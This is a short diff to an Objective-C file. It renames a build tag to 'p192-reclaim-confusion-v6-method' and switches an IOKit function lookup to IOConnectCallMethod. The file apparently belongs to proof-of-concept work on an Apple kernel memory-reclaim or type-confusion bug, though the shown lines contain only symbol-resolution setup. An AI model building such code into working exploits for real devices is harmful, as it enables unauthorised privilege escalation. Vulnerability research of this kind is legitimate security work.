@@ -36,7 +36,7 @@
 #import <string.h>
 #import <unistd.h>
 
-#define P192_BUILD @"p192-reclaim-confusion-v5-readerfix"
+#define P192_BUILD @"p192-reclaim-confusion-v6-method"
 
 typedef mach_port_t io_service_t;
 extern kern_return_t mach_vm_allocate(vm_map_t, mach_vm_address_t *, mach_vm_size_t, int);
@@ -88,7 +88,7 @@ static void p192_guards(void) {
     kern_return_t (*callScalar)(mach_port_t, uint32_t, const uint64_t *, uint32_t,
                                 void *, uint32_t *, void *, uint32_t *, void *, uint32_t *) =
         (kern_return_t (*)(mach_port_t, uint32_t, const uint64_t *, uint32_t,
-                           void *, uint32_t *, void *, uint32_t *, void *, uint32_t *))dlsym(iokit, "IOConnectCallScalarMethod");
+                           void *, uint32_t *, void *, uint32_t *, void *, uint32_t *))dlsym(iokit, "IOConnectCallMethod");
     mach_port_t *pMain = (mach_port_t *)dlsym(iokit, "kIOMainPortDefault");
     if (!pMain) pMain = (mach_port_t *)dlsym(iokit, "kIOMasterPortDefault");
     if (!pMatch || !pGet || !pRel || !devCreate || !devConn || !callStruct || !callScalar || !pMain) {
